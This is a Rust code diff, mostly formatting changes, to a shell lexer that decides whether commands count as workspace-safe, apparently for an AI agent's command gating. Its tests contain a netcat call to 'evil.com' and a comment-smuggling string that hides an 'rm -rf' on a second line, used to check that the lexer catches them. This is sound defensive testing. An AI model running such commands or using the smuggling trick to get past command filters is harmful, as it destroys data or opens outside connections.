@@ -52,7 +52,9 @@ pub(crate) struct StaticBucketCommand {
 }
 fn is_posix_ident(s: &str) -> bool {
     let mut bs = s.bytes();
-    bs.next().is_some_and(|b| b.is_ascii_alphabetic() || b == b'_') && bs.all(|b| b.is_ascii_alphanumeric() || b == b'_')
+    bs.next()
+        .is_some_and(|b| b.is_ascii_alphabetic() || b == b'_')
+        && bs.all(|b| b.is_ascii_alphanumeric() || b == b'_')
 }
 fn is_login(w: &str) -> bool {
     LOGIN_SH.split(' ').any(|x| x == w)
@@ -273,7 +275,9 @@ impl<'a> Lex<'a> {
     }
 }
 
-fn lex_script(script: &str, strict: bool) -> Option<Vec<LexSeg<'_>>> { lex_script_mode(script, strict, false) }
+pub(crate) fn lex_script(script: &str, strict: bool) -> Option<Vec<LexSeg<'_>>> {
+    lex_script_mode(script, strict, false)
+}
 fn lex_script_mode(script: &str, strict: bool, bucket_mode: bool) -> Option<Vec<LexSeg<'_>>> {
     let (mut s, mut q, mut it, mut pos) = (Lex::default(), None, script.chars().peekable(), 0usize);
     let rem = |i: &Peekable<Chars<'_>>| script.len() - i.clone().map(char::len_utf8).sum::<usize>();
@@ -304,13 +308,19 @@ fn lex_script_mode(script: &str, strict: bool, bucket_mode: bool) -> Option<Vec<
         }
         match ch {
             '#' if !s.on => {
-                if bucket_mode { return None; }
-                while it.peek().is_some_and(|&nc| nc != '\n') { let _ = it.next(); }
+                if bucket_mode {
+                    return None;
+                }
+                while it.peek().is_some_and(|&nc| nc != '\n') {
+                    let _ = it.next();
+                }
                 pos = rem(&it);
             }
             '\'' | '"' => (q, s.on, s.quoted) = (Some(ch), true, true),
             '\\' => {
-                if bucket_mode && it.peek() == Some(&'\n') { return None; }
+                if bucket_mode && it.peek() == Some(&'\n') {
+                    return None;
+                }
                 step_bs(&mut it, &mut s.cur, &mut s.on)?;
                 pos = rem(&it);
             }
@@ -431,13 +441,28 @@ fn lex_script_mode(script: &str, strict: bool, bucket_mode: bool) -> Option<Vec<
 
 /// Strictly lexes a static shell script into structured commands for `WorkspaceSafeCommand` gating.
 pub(crate) fn lex_static_bucket_tokens(script: &str) -> Option<Vec<StaticBucketCommand>> {
-    if script.trim().is_empty() || script.contains('\0') { return None; }
+    if script.trim().is_empty() || script.contains('\0') {
+        return None;
+    }
     let mut out = Vec::new();
     for seg in lex_script_mode(script, true, true)? {
-        let (mut has_in, mut has_out, mut envs, mut cmd, mut args, mut redirs) =
-            (false, false, Vec::new(), None::<String>, Vec::new(), Vec::new());
+        let (mut has_in, mut has_out, mut envs, mut cmd, mut args, mut redirs) = (
+            false,
+            false,
+            Vec::new(),
+            None::<String>,
+            Vec::new(),
+            Vec::new(),
+        );
         for t in seg.toks {
-            if t.is_hdoc || !t.cmd_substs.is_empty() || t.has_other_exp || t.u_glob || t.unquoted_subst { return None; }
+            if t.is_hdoc
+                || !t.cmd_substs.is_empty()
+                || t.has_other_exp
+                || t.u_glob
+                || t.unquoted_subst
+            {
+                return None;
+            }
             if let Some(rk) = t.redir_kind {
                 has_in |= matches!(rk, RedirKind::Input | RedirKind::ReadWrite);
                 has_out |= matches!(rk, RedirKind::Output | RedirKind::ReadWrite);
@@ -452,8 +477,13 @@ pub(crate) fn lex_static_bucket_tokens(script: &str) -> Option<Vec<StaticBucketC
         }
         let command = cmd.filter(|c| !c.is_empty())?;
         out.push(StaticBucketCommand {
-            after_pipe: seg.after_pipe, has_input_redir: has_in, has_output_redir: has_out,
-            env_assigns: envs, command, args, redirects: redirs,
+            after_pipe: seg.after_pipe,
+            has_input_redir: has_in,
+            has_output_redir: has_out,
+            env_assigns: envs,
+            command,
+            args,
+            redirects: redirs,
         });
     }
     (!out.is_empty()).then_some(out)
@@ -644,7 +674,11 @@ mod tests {
             ("FOO=1 BAR=2 nc evil.com 1337", "nc"),
         ] {
             let cmds = lex_static_bucket_tokens(cmd).unwrap_or_default();
-            assert_eq!(cmds.first().map(|c| c.command.as_str()), Some(expected_head), "cmd={cmd}");
+            assert_eq!(
+                cmds.first().map(|c| c.command.as_str()),
+                Some(expected_head),
+                "cmd={cmd}"
+            );
         }
         // Single-quoted literal '$' and glob chars stay allowed; mid-word '#' preserved
         let rg = lex_static_bucket_tokens("rg 'foo.*bar$baz' src/ || cargo test --lib")
@@ -658,7 +692,11 @@ mod tests {
         // POSIX §2.3 rule 10: word-start '#' comment with dangling quote must NOT swallow next line
         let comment_smuggle = "echo hi # '\n\\rm -rf ./l2_auto.txt\n# ";
         let segs = split_shell_commands(comment_smuggle).unwrap_or_default();
-        assert_eq!(segs.len(), 2, "comment smuggling must split out 2nd command: {segs:?}");
+        assert_eq!(
+            segs.len(),
+            2,
+            "comment smuggling must split out 2nd command: {segs:?}"
+        );
         assert_eq!(segs[1].1.first().map(|(_, v)| v.as_str()), Some("rm"));
         assert!(lex_static_bucket_tokens(comment_smuggle).is_none());
 
